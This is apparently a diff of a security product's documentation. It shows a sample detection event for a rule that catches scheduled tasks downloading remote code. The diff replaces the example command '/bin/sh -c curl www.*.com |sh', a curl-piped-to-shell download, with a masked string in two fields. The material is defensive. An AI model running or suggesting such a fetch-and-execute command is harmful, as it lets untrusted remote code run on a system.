@@ -22,7 +22,7 @@ Output:
                 "Hostip": "10.*.*.1",
                 "User": "root:root",
                 "Platform": 4,
-                "BashCmd": "/bin/sh -c curl www.*.com |sh",
+                "BashCmd": "/bin/sh *********************",
                 "RuleId": 150,
                 "RuleName": "系统规则(标准)-计划任务远程下载",
                 "RuleLevel": 2,
@@ -33,7 +33,7 @@ Output:
                 "Pid": "27605",
                 "Exe": "/usr/bin/bash",
                 "ModifyTime": "2024-10-17 20:09:01",
-                "RegexBashCmd": "/bin/sh -c curl www.*.com |sh",
+                "RegexBashCmd": "/bin/sh *********************",
                 "RuleCategory": 0,
                 "HostName": "机器名称"
             }
